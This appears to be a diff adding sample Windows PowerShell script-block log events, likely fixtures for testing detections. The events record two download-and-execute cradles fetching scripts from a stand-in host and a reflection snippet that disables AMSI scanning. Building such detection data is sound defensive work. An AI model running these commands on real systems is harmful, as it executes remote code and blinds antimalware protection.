@@ -1,0 +1,3 @@
+{"EventID":4104,"Computer":"WIN01","ScriptBlockText":"IEX (New-Object Net.WebClient).DownloadString('http://example.test/a.ps1')","@timestamp":"2026-12-18T00:00:00Z"}
+{"EventID":4104,"Computer":"WIN01","ScriptBlockText":"$wc = New-Object System.Net.WebClient; $s = $wc.DownloadString('http://example.test/b'); Invoke-Expression $s","@timestamp":"2026-12-18T00:01:00Z"}
+{"EventID":4104,"Computer":"WIN01","ScriptBlockText":"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static')","@timestamp":"2026-12-18T00:02:00Z"}
